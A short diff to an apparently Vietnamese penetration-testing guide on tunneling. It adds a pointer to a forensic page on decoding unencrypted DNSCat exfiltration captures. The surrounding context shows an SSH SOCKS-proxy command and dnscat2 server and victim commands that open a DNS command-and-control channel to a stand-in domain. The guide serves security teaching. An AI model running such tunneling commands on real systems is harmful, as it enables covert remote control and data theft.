@@ -676,6 +676,8 @@ ssh <user>@1.1.1.2 -C -c blowfish-cbc,arcfour -o CompressionLevel=9 -D 1080
 
 Dnscat2 thiết lập một kênh chỉ huy và điều khiển được mã hóa qua DNS; các lệnh máy chủ và máy khách bên dưới tuân theo cách sử dụng được tài liệu hóa.<sup>[[32]](#references)</sup>
 
+Nếu thay vào đó bạn có bản ghi **truy xuất dữ liệu DNSCat không mã hóa**, hãy xem [Giải mã PCAP DNSCat và khôi phục luồng](../generic-methodologies-and-resources/basic-forensic-methodology/pcap-inspection/dnscat-exfiltration.md). Quy trình pháp y đó có các điều kiện tiên quyết khác với việc thiết lập một đường hầm được mã hóa.
+
 ```bash
 attacker> ruby ./dnscat2.rb tunneldomain.com
 victim> ./dnscat2 tunneldomain.com
